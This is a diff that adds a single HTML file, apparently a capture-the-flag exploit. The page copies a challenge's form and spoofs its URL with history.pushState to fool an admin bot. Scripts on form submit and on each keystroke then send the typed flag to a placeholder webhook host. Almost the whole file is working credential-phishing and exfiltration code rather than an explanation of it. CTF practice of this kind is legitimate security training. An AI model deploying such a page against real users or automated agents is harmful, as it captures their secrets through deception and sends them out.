@@ -1,0 +1,52 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <title>Fake Challenge Page</title>
+  <style>
+    /* Optional: Make it look innocent if needed */
+    body { font-family: sans-serif; }
+  </style>
+  <script>
+    // Fake the URL to trick the bot's current_url check
+    history.pushState({}, '', '/challenge');
+  </script>
+</head>
+<body>
+  <!-- Mimic the expected structure for the bot's XPath -->
+  <fieldset>
+    <h3>Sanity Check</h3>
+    <p>Welcome! Flag is <!-- not --> <code>fake_flag</code></p>
+    <form method="post">
+      <p>Flag: <input name="flag" autocomplete="off" placeholder="firebird{...}"></p>
+      <input type="hidden" name="id" value="1">
+      <input type="submit" class="submit-flag">
+    </form>
+  </fieldset>
+
+  <script>
+    // Capture the FLAG when the bot submits (or types it in)
+    const form = document.querySelector('form');
+    form.addEventListener('submit', (e) => {
+      e.preventDefault();  // Stop actual submission if needed
+      const flagValue = document.querySelector('input[name="flag"]').value;
+      // Send to your webhook (adjust URL)
+      fetch('https://your-webhook.site/log', {
+        method: 'POST',
+        body: JSON.stringify({ flag: flagValue }),
+        headers: { 'Content-Type': 'application/json' }
+      });
+      console.log('Flag captured: ' + flagValue);  // Optional for testing
+      // Optionally allow submission to continue
+      form.submit();
+    });
+
+    // Optional: Monitor typing if the bot sends keys
+    document.querySelector('input[name="flag"]').addEventListener('input', (e) => {
+      fetch('https://your-webhook.site/log', {
+        method: 'POST',
+        body: JSON.stringify({ partialFlag: e.target.value })
+      });
+    });
+  </script>
+</body>
+</html>
